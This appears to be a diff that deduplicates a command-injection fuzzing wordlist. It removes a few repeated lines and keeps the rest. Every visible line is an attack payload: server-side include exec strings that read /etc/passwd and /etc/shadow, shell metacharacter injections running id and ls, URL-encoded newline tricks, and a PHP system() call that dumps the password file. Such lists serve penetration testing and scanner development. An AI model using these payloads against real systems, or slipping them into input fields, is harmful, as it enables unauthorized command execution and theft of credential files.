@@ -1,7 +1,6 @@
 &lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/passwd&quot;--&gt;
 &lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/shadow&quot;--&gt;
 &lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
-&lt;!--#exec%20cmd=&quot;/usr/bin/id;--&gt;
 /index.html|id|
 ";id;"
 ';id;'
@@ -47,7 +46,6 @@ a;id|
 a)|id
 a|id
 a)|id;
-a|id
 |/bin/ls -al
 a);/usr/bin/id
 a;/usr/bin/id
@@ -58,7 +56,6 @@ a;/usr/bin/id|
 a)|/usr/bin/id
 a|/usr/bin/id
 a)|/usr/bin/id;
-a|/usr/bin/id
 ;system('cat%20/etc/passwd')
 ;system('id')
 ;system('/usr/bin/id')
@@ -79,5 +76,4 @@ a|/usr/bin/id
 & id
 ; id
 %0a id %0a
-`id`
 $;/usr/bin/id
